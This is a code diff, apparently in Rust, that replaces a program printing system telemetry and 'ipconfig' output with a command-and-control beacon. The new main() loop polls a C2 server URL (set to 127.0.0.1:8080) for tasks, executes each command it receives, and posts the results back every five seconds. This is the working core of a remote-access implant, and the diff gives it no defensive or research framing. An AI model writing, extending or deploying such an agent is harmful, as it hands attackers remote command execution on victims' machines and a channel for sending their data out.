@@ -2,8 +2,7 @@ mod commands;
 mod system_telemetry;
 mod protocol;
 use crate::commands::CommandOutput;
-use crate::system_telemetry::SystemTelemetry;
-use crate::protocol::{Command, Response};
+use crate::protocol::{Command , Response};
 
 pub fn handle_command(cmd: Command) -> Response {
     match cmd {
@@ -23,10 +22,29 @@ pub fn handle_command(cmd: Command) -> Response {
         },
     }
 }
-fn main() {
-    let systeminfo = SystemTelemetry::collect().to_json();
-    println!("Данные о системе: {systeminfo}");
 
-    let some_command = CommandOutput::output("ipconfig").to_json();
-    println!("Результат выполнения: {some_command}")
+#[tokio::main]
+async fn main() {
+    let client = reqwest::Client::new();
+    let c2_server_url = "http://127.0.0.1:8080";
+
+    loop {
+        let pool_url = format!("{}/tasks", c2_server_url);
+
+        if let Ok(response) = client.get(&pool_url).send().await {
+
+            if let Ok(command) = response.json::<Command>().await {  
+                
+                let result_response = handle_command(command);
+
+                let result_url = format!("{}/results", c2_server_url);
+                let _ = client.post(&result_url)
+                    .json(&result_response)
+                    .send()
+                    .await;
+            }
+        }
+
+        tokio::time::sleep(std::time::Duration::from_secs(5)).await;
+    }
 }
